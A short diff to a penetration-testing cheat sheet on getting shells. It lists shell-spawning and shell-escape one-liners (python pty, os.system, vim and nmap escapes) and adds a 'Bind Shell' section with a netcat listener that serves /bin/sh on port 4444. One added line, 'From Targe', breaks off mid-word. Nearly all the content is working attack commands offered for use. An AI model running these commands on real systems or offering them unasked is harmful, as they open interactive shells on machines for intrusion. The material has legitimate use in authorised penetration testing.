@@ -1,6 +1,6 @@
 http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet
 
-## Shell Spawning
+## Reverse Shell Spawning From The Target Machine
 
 * python -c 'import pty; pty.spawn("/bin/sh")'
 * echo os.system('/bin/bash')
@@ -17,3 +17,8 @@ http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet
 * :set shell=/bin/bash:shell
 * (From within nmap)
 * !sh
+
+## Bind Shell
+
+From Targe
+nc -lvp 4444 -e /bin/sh
